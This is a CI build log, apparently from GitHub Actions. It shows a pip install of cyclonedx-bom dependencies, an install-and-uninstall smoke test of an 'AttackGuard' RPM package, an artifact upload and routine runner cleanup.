+2026-12-08T10:39:24.4116449Z   Downloading rfc3987_syntax-1.1.0-py3-none-any.whl.metadata (7.7 kB)
+2026-12-08T10:39:24.4205058Z Collecting uri-template (from jsonschema[format-nongpl]<5,>=4.25->cyclonedx-python-lib[validation]<12,>=11.12->cyclonedx-bom)
+2026-12-08T10:39:24.4209786Z   Obtaining dependency information for uri-template from https://files.pythonhosted.org/packages/e7/00/3fca040d7cf8a32776d3d81a00c8ee7457e00f80c649f1e4a863c8321ae9/uri_template-1.3.0-py3-none-any.whl.metadata
+2026-12-08T10:39:24.4269174Z   Downloading uri_template-1.3.0-py3-none-any.whl.metadata (8.8 kB)
+2026-12-08T10:39:24.4379869Z Collecting webcolors>=24.6.0 (from jsonschema[format-nongpl]<5,>=4.25->cyclonedx-python-lib[validation]<12,>=11.12->cyclonedx-bom)
+2026-12-08T10:39:24.4381050Z   Obtaining dependency information for webcolors>=24.6.0 from https://files.pythonhosted.org/packages/e2/cc/e097523dd85c9cf5d354f78310927f1656c422bd7b2613b2db3e3f9a0f2c/webcolors-25.10.0-py3-none-any.whl.metadata
+2026-12-08T10:39:24.4444301Z   Downloading webcolors-25.10.0-py3-none-any.whl.metadata (2.2 kB)
+2026-12-08T10:39:24.4589643Z Collecting boolean.py>=4.0 (from license-expression<31,>=30->cyclonedx-python-lib[validation]<12,>=11.12->cyclonedx-bom)
+2026-12-08T10:39:24.4590940Z   Obtaining dependency information for boolean.py>=4.0 from https://files.pythonhosted.org/packages/e5/ca/78d423b324b8d77900030fa59c4aa9054261ef0925631cd2501dd015b7b7/boolean_py-5.0-py3-none-any.whl.metadata
+2026-12-08T10:39:24.4653298Z   Downloading boolean_py-5.0-py3-none-any.whl.metadata (2.3 kB)
+2026-12-08T10:39:24.4784705Z Collecting defusedxml<0.8.0,>=0.7.1 (from py-serializable<3,>=2.1.0->cyclonedx-python-lib[validation]<12,>=11.12->cyclonedx-bom)
+2026-12-08T10:39:24.4785882Z   Obtaining dependency information for defusedxml<0.8.0,>=0.7.1 from https://files.pythonhosted.org/packages/07/6c/aa3f2f849e01cb6a001cd8554a88d4c77c5c1a31c95bdf1cf9301e6d9ef4/defusedxml-0.7.1-py2.py3-none-any.whl.metadata
+2026-12-08T10:39:24.4849536Z   Downloading defusedxml-0.7.1-py2.py3-none-any.whl.metadata (32 kB)
+2026-12-08T10:39:24.5286123Z Collecting lark>=1.2.2 (from rfc3987-syntax>=1.1.0->jsonschema[format-nongpl]<5,>=4.25->cyclonedx-python-lib[validation]<12,>=11.12->cyclonedx-bom)
+2026-12-08T10:39:24.5287848Z   Obtaining dependency information for lark>=1.2.2 from https://files.pythonhosted.org/packages/82/3d/14ce75ef66813643812f3093ab17e46d3a206942ce7376d31ec2d36229e7/lark-1.3.1-py3-none-any.whl.metadata
+2026-12-08T10:39:24.5349415Z   Downloading lark-1.3.1-py3-none-any.whl.metadata (1.8 kB)
+2026-12-08T10:39:24.5631737Z Collecting arrow>=0.15.0 (from isoduration->jsonschema[format-nongpl]<5,>=4.25->cyclonedx-python-lib[validation]<12,>=11.12->cyclonedx-bom)
+2026-12-08T10:39:24.5632863Z   Obtaining dependency information for arrow>=0.15.0 from https://files.pythonhosted.org/packages/ed/c9/d7977eaacb9df673210491da99e6a247e93df98c715fc43fd136ce1d3d33/arrow-1.4.0-py3-none-any.whl.metadata
+2026-12-08T10:39:24.5694372Z   Downloading arrow-1.4.0-py3-none-any.whl.metadata (7.7 kB)
+2026-12-08T10:39:24.5898576Z Collecting six (from rfc3339-validator->jsonschema[format-nongpl]<5,>=4.25->cyclonedx-python-lib[validation]<12,>=11.12->cyclonedx-bom)
+2026-12-08T10:39:24.5899678Z   Obtaining dependency information for six from https://files.pythonhosted.org/packages/b7/ce/149a00dd41f10bc29e5921b496af8b574d8413afcd5e30dfa0ed46c2cc5e/six-1.17.0-py2.py3-none-any.whl.metadata
+2026-12-08T10:39:24.5962226Z   Downloading six-1.17.0-py2.py3-none-any.whl.metadata (1.7 kB)
+2026-12-08T10:39:24.6376906Z Collecting python-dateutil>=2.7.0 (from arrow>=0.15.0->isoduration->jsonschema[format-nongpl]<5,>=4.25->cyclonedx-python-lib[validation]<12,>=11.12->cyclonedx-bom)
+2026-12-08T10:39:24.6377946Z   Obtaining dependency information for python-dateutil>=2.7.0 from https://files.pythonhosted.org/packages/2f/a9/52b89563d154433d79b51ed1eb4842bf7334cb2696891a7fe135618853d7/python_dateutil-4.0.0-py3-none-any.whl.metadata
+2026-12-08T10:39:24.6439182Z   Downloading python_dateutil-4.0.0-py3-none-any.whl.metadata (7.3 kB)
+2026-12-08T10:39:24.6572769Z Collecting tzdata (from arrow>=0.15.0->isoduration->jsonschema[format-nongpl]<5,>=4.25->cyclonedx-python-lib[validation]<12,>=11.12->cyclonedx-bom)
+2026-12-08T10:39:24.6574155Z   Obtaining dependency information for tzdata from https://files.pythonhosted.org/packages/0a/66/9a06c2227fedfd4919f0eaaa8b94377d9730882a7e4f95823c9a331ab5e1/tzdata-2026.6-py2.py3-none-any.whl.metadata
+2026-12-08T10:39:24.6635391Z   Downloading tzdata-2026.6-py2.py3-none-any.whl.metadata (1.4 kB)
+2026-12-08T10:39:24.6849975Z Downloading cyclonedx_bom-9.0.2-py3-none-any.whl (62 kB)
+2026-12-08T10:39:24.6875707Z    ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 62.4/62.4 kB 49.9 MB/s eta 0:00:00
+2026-12-08T10:39:24.6974349Z Downloading chardet-7.7.0-cp312-cp312-manylinux2014_aarch64.manylinux_2_17_aarch64.manylinux_2_28_aarch64.whl (1.6 MB)
+2026-12-08T10:39:24.7158866Z    ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 1.6/1.6 MB 92.5 MB/s eta 0:00:00
+2026-12-08T10:39:24.7220729Z Downloading packageurl_python-0.17.6-py3-none-any.whl (36 kB)
+2026-12-08T10:39:24.7282315Z Downloading pip_requirements_parser-32.0.1-py3-none-any.whl (35 kB)
+2026-12-08T10:39:24.7349415Z Downloading license_expression-30.4.4-py3-none-any.whl (120 kB)
+2026-12-08T10:39:24.7356915Z    ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 120.6/120.6 kB 655.3 MB/s eta 0:00:00
+2026-12-08T10:39:24.7434782Z Downloading lxml-6.2.1-cp312-cp312-manylinux_2_26_aarch64.manylinux_2_28_aarch64.whl (5.0 MB)
+2026-12-08T10:39:24.7552264Z    ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 5.0/5.0 MB 468.3 MB/s eta 0:00:00
+2026-12-08T10:39:24.7613029Z Downloading py_serializable-2.2.0-py3-none-any.whl (23 kB)
+2026-12-08T10:39:24.7674547Z Downloading referencing-0.37.0-py3-none-any.whl (26 kB)
+2026-12-08T10:39:24.7736631Z Downloading sortedcontainers-2.4.0-py2.py3-none-any.whl (29 kB)
+2026-12-08T10:39:24.7798861Z Downloading typing_extensions-4.16.0-py3-none-any.whl (45 kB)
+2026-12-08T10:39:24.7810065Z    ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 45.6/45.6 kB 547.4 MB/s eta 0:00:00
+2026-12-08T10:39:24.7872857Z Downloading cyclonedx_python_lib-11.14.0-py3-none-any.whl (539 kB)
+2026-12-08T10:39:24.7889045Z    ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 540.0/540.0 kB 672.2 MB/s eta 0:00:00
+2026-12-08T10:39:24.7952509Z Downloading pyparsing-3.3.3-py3-none-any.whl (126 kB)
+2026-12-08T10:39:24.7962353Z    ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 126.4/126.4 kB 648.1 MB/s eta 0:00:00
+2026-12-08T10:39:24.8022836Z Downloading attrs-26.1.0-py3-none-any.whl (67 kB)
+2026-12-08T10:39:24.8031680Z    ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 67.5/67.5 kB 598.8 MB/s eta 0:00:00
+2026-12-08T10:39:24.8098379Z Downloading boolean_py-5.0-py3-none-any.whl (26 kB)
+2026-12-08T10:39:24.8159374Z Downloading defusedxml-0.7.1-py2.py3-none-any.whl (25 kB)
+2026-12-08T10:39:24.8228141Z Downloading jsonpointer-3.12-py3-none-any.whl (10 kB)
+2026-12-08T10:39:24.8293533Z Downloading jsonschema_specifications-2025.9.1-py3-none-any.whl (18 kB)
+2026-12-08T10:39:24.8355998Z Downloading rfc3986_validator-0.1.1-py2.py3-none-any.whl (4.2 kB)
+2026-12-08T10:39:24.8416800Z Downloading rfc3987_syntax-1.1.0-py3-none-any.whl (8.0 kB)
+2026-12-08T10:39:24.8480649Z Downloading rpds_py-2026.9.1-cp312-cp312-manylinux_2_17_aarch64.manylinux2014_aarch64.whl (373 kB)
+2026-12-08T10:39:24.8496148Z    ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 373.1/373.1 kB 684.3 MB/s eta 0:00:00
+2026-12-08T10:39:24.8558475Z Downloading webcolors-25.10.0-py3-none-any.whl (14 kB)
+2026-12-08T10:39:24.8621331Z Downloading fqdn-1.6.0-py3-none-any.whl (12 kB)
+2026-12-08T10:39:24.8682273Z Downloading idna-3.21-py3-none-any.whl (69 kB)
+2026-12-08T10:39:24.8694131Z    ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 69.8/69.8 kB 557.5 MB/s eta 0:00:00
+2026-12-08T10:39:24.8753855Z Downloading isoduration-20.11.0-py3-none-any.whl (11 kB)
+2026-12-08T10:39:24.8814570Z Downloading jsonschema-4.26.0-py3-none-any.whl (90 kB)
+2026-12-08T10:39:24.8824696Z    ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 90.6/90.6 kB 636.9 MB/s eta 0:00:00
+2026-12-08T10:39:24.8885024Z Downloading rfc3339_validator-0.1.4-py2.py3-none-any.whl (3.5 kB)
+2026-12-08T10:39:24.8945714Z Downloading uri_template-1.3.0-py3-none-any.whl (11 kB)
+2026-12-08T10:39:24.9006744Z Downloading arrow-1.4.0-py3-none-any.whl (68 kB)
+2026-12-08T10:39:24.9016553Z    ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 68.8/68.8 kB 545.4 MB/s eta 0:00:00
+2026-12-08T10:39:24.9077959Z Downloading lark-1.3.1-py3-none-any.whl (113 kB)
+2026-12-08T10:39:24.9088316Z    ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 113.2/113.2 kB 616.3 MB/s eta 0:00:00
+2026-12-08T10:39:24.9150567Z Downloading six-1.17.0-py2.py3-none-any.whl (11 kB)
+2026-12-08T10:39:24.9213924Z Downloading python_dateutil-4.0.0-py3-none-any.whl (92 kB)
+2026-12-08T10:39:24.9224156Z    ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 92.9/92.9 kB 606.9 MB/s eta 0:00:00
+2026-12-08T10:39:24.9291935Z Downloading tzdata-2026.6-py2.py3-none-any.whl (348 kB)
+2026-12-08T10:39:24.9308162Z    ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 348.2/348.2 kB 630.7 MB/s eta 0:00:00
+2026-12-08T10:39:25.0201747Z Installing collected packages: sortedcontainers, boolean.py, webcolors, uri-template, tzdata, typing_extensions, six, rpds-py, rfc3986-validator, pyparsing, packageurl-python, lxml, license-expression, lark, jsonpointer, idna, fqdn, defusedxml, chardet, attrs, rfc3987-syntax, rfc3339-validator, referencing, python-dateutil, py-serializable, pip-requirements-parser, jsonschema-specifications, cyclonedx-python-lib, arrow, jsonschema, isoduration, cyclonedx-bom
+2026-12-08T10:39:25.7157421Z WARNING: Running pip as the 'root' user can result in broken permissions and conflicting behaviour with the system package manager. It is recommended to use a virtual environment instead: https://pip.pypa.io/warnings/venv
+2026-12-08T10:39:25.7159687Z Successfully installed arrow-1.4.0 attrs-26.1.0 boolean.py-5.0 chardet-7.7.0 cyclonedx-bom-9.0.2 cyclonedx-python-lib-11.14.0 defusedxml-0.7.1 fqdn-1.6.0 idna-3.21 isoduration-20.11.0 jsonpointer-3.12 jsonschema-4.26.0 jsonschema-specifications-2025.9.1 lark-1.3.1 license-expression-30.4.4 lxml-6.2.1 packageurl-python-0.17.6 pip-requirements-parser-32.0.1 py-serializable-2.2.0 pyparsing-3.3.3 python-dateutil-4.0.0 referencing-0.37.0 rfc3339-validator-0.1.4 rfc3986-validator-0.1.1 rfc3987-syntax-1.1.0 rpds-py-2026.9.1 six-1.17.0 sortedcontainers-2.4.0 typing_extensions-4.16.0 tzdata-2026.6 uri-template-1.3.0 webcolors-25.10.0
+2026-12-08T10:39:28.2213738Z ##[group]Run rpm -i dist/attackguard-*.rpm
+2026-12-08T10:39:28.2214026Z [36;1mrpm -i dist/attackguard-*.rpm[0m
+2026-12-08T10:39:28.2214217Z [36;1mattackguard --version[0m
+2026-12-08T10:39:28.2214415Z [36;1mtest -f /etc/attackguard/attackguard.json[0m
+2026-12-08T10:39:28.2214627Z [36;1mrpm -e attackguard[0m
+2026-12-08T10:39:28.2214791Z [36;1mtest ! -e /opt/attackguard[0m
+2026-12-08T10:39:28.2215060Z shell: sh -e {0}
+2026-12-08T10:39:28.2215198Z ##[endgroup]
+2026-12-08T10:39:28.6239395Z Wrote /etc/attackguard/attackguard.json for linux. Edit 'sources' and 'alerts', then run: attackguard baseline && attackguard scan
+2026-12-08T10:39:30.7529103Z 0.2.0
+2026-12-08T10:39:30.8198969Z No blocks recorded.
+2026-12-08T10:39:30.8333487Z AttackGuard removed. Config and history kept in /etc/attackguard and /var/lib/attackguard.
+2026-12-08T10:39:30.8467075Z ##[group]Run actions/upload-artifact@v4
+2026-12-08T10:39:30.8467278Z with:
+2026-12-08T10:39:30.8467414Z   name: linux-ubuntu-24.04-arm
+2026-12-08T10:39:30.8467587Z   path: dist/attackguard*.*
+2026-12-08T10:39:30.8467745Z   if-no-files-found: warn
+2026-12-08T10:39:30.8467897Z   compression-level: 6
+2026-12-08T10:39:30.8468037Z   overwrite: false
+2026-12-08T10:39:30.8468178Z   include-hidden-files: false
+2026-12-08T10:39:30.8468337Z ##[endgroup]
+2026-12-08T10:39:30.8471220Z ##[command]/usr/bin/docker exec  3ecb675cc47b9ec96089e33e6731f8bcbb1d9270f7a1438b0510cf6a5dece133 sh -c "cat /etc/*release | grep ^ID"
+2026-12-08T10:39:30.9931496Z (node:1292) [DEP0040] DeprecationWarning: The `punycode` module is deprecated. Please use a userland alternative instead.
+2026-12-08T10:39:30.9932002Z (Use `node --trace-deprecation ...` to show where the warning was created)
+2026-12-08T10:39:30.9974178Z With the provided path, there will be 4 files uploaded
+2026-12-08T10:39:30.9977908Z Artifact name is valid!
+2026-12-08T10:39:30.9987442Z Root directory input is valid!
+2026-12-08T10:39:31.3743517Z Beginning upload of artifact content to blob storage
+2026-12-08T10:39:31.5423029Z (node:1292) [DEP0169] DeprecationWarning: `url.parse()` behavior is not standardized and prone to errors that have security implications. Use the WHATWG URL API instead. CVEs are not issued for `url.parse()` vulnerabilities.
+2026-12-08T10:39:32.4185599Z Uploaded bytes 8388608
+2026-12-08T10:39:32.6562901Z Uploaded bytes 16777216
+2026-12-08T10:39:32.9577085Z Uploaded bytes 24556001
+2026-12-08T10:39:33.0290585Z Finished uploading artifact content to blob storage!
+2026-12-08T10:39:33.0291055Z SHA256 digest of uploaded artifact zip is e595528e07ff6be7a63b6975731ee6087348891c5dab6d5cfa493e4c1fa0bcb3
+2026-12-08T10:39:33.0291421Z Finalizing artifact upload
+2026-12-08T10:39:33.4190591Z Artifact linux-ubuntu-24.04-arm.zip successfully finalized. Artifact ID 16158108883
+2026-12-08T10:39:33.4191691Z Artifact linux-ubuntu-24.04-arm has been successfully uploaded! Final size is 24556001 bytes. Artifact ID is 16158108883
+2026-12-08T10:39:33.4192905Z Artifact download URL: https://github.com/hksit/AttackGuard/actions/runs/48041721564/artifacts/16158108883
+2026-12-08T10:39:33.4381737Z Post job cleanup.
+2026-12-08T10:39:33.4387367Z ##[command]/usr/bin/docker exec  3ecb675cc47b9ec96089e33e6731f8bcbb1d9270f7a1438b0510cf6a5dece133 sh -c "cat /etc/*release | grep ^ID"
+2026-12-08T10:39:33.5351542Z [command]/usr/bin/git version
+2026-12-08T10:39:33.5379498Z git version 2.43.7
+2026-12-08T10:39:33.5410688Z Temporarily overriding HOME='/__w/_temp/c88a9eaf-63c5-463f-a43b-edfc4b933a9e' before making global git config changes
+2026-12-08T10:39:33.5411453Z Adding repository directory to the temporary git global config as a safe directory
+2026-12-08T10:39:33.5422989Z [command]/usr/bin/git config --global --add safe.directory /__w/AttackGuard/AttackGuard
+2026-12-08T10:39:33.5445708Z [command]/usr/bin/git config --local --name-only --get-regexp core\.sshCommand
+2026-12-08T10:39:33.5470268Z [command]/usr/bin/git submodule foreach --recursive sh -c "git config --local --name-only --get-regexp 'core\.sshCommand' && git config --local --unset-all 'core.sshCommand' || :"
+2026-12-08T10:39:33.5714859Z [command]/usr/bin/git config --local --name-only --get-regexp http\.https\:\/\/github\.com\/\.extraheader
+2026-12-08T10:39:33.5735202Z http.https://github.com/.extraheader
+2026-12-08T10:39:33.5740017Z [command]/usr/bin/git config --local --unset-all http.https://github.com/.extraheader
+2026-12-08T10:39:33.5766790Z [command]/usr/bin/git submodule foreach --recursive sh -c "git config --local --name-only --get-regexp 'http\.https\:\/\/github\.com\/\.extraheader' && git config --local --unset-all 'http.https://github.com/.extraheader' || :"
+2026-12-08T10:39:33.6005478Z [command]/usr/bin/git config --local --name-only --get-regexp ^includeIf\.gitdir:
+2026-12-08T10:39:33.6028119Z [command]/usr/bin/git submodule foreach --recursive git config --local --show-origin --name-only --get-regexp remote.origin.url
+2026-12-08T10:39:33.6345449Z Stop and remove container: 1f46849c2dd74d0cbf6cccdc675c4bc2_rockylinux8_2a0fc9
+2026-12-08T10:39:33.6348042Z ##[command]/usr/bin/docker rm --force 3ecb675cc47b9ec96089e33e6731f8bcbb1d9270f7a1438b0510cf6a5dece133
+2026-12-08T10:39:36.6178931Z 3ecb675cc47b9ec96089e33e6731f8bcbb1d9270f7a1438b0510cf6a5dece133
+2026-12-08T10:39:36.6200575Z Remove container network: github_network_7494617be8664777a0514bfa6084ae51
+2026-12-08T10:39:36.6203293Z ##[command]/usr/bin/docker network rm github_network_7494617be8664777a0514bfa6084ae51
+2026-12-08T10:39:36.7090088Z github_network_7494617be8664777a0514bfa6084ae51
+2026-12-08T10:39:36.7147390Z Cleaning up orphan processes
+2026-12-08T10:39:36.7362117Z ##[warning]Node.js 20 is deprecated. The following actions target Node.js 20 but are being forced to run on Node.js 24: actions/checkout@v4, actions/upload-artifact@v4. For more information see: https://github.blog/changelog/2025-09-19-deprecation-of-node-20-on-github-actions-runners/
